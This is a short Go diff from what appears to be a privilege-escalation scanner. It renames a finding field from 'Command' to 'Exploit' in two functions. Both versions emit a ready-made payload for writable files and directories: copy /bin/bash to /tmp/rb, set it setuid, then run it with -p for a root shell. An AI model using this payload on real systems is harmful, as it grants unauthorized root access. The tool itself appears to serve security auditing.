@@ -71,7 +71,7 @@ func fileFinding(t probe.Target, item surface) []probe.Finding {
 	if !writable {
 		return nil
 	}
-	finding.Command = "echo 'cp /bin/bash /tmp/rb; chmod +s /tmp/rb' >> " + item.path + "   # then: /tmp/rb -p"
+	finding.Exploit = "echo 'cp /bin/bash /tmp/rb; chmod +s /tmp/rb' >> " + item.path + "   # then: /tmp/rb -p"
 	return []probe.Finding{finding}
 }
 
@@ -87,7 +87,7 @@ func dirFindings(t probe.Target, dir surface) []probe.Finding {
 
 	findings := []probe.Finding{}
 	if writable {
-		finding.Command = "echo 'cp /bin/bash /tmp/rb; chmod +s /tmp/rb' > " + path.Join(dir.path, snippetName(dir)) + "   # then: /tmp/rb -p"
+		finding.Exploit = "echo 'cp /bin/bash /tmp/rb; chmod +s /tmp/rb' > " + path.Join(dir.path, snippetName(dir)) + "   # then: /tmp/rb -p"
 		findings = append(findings, finding)
 	}
 
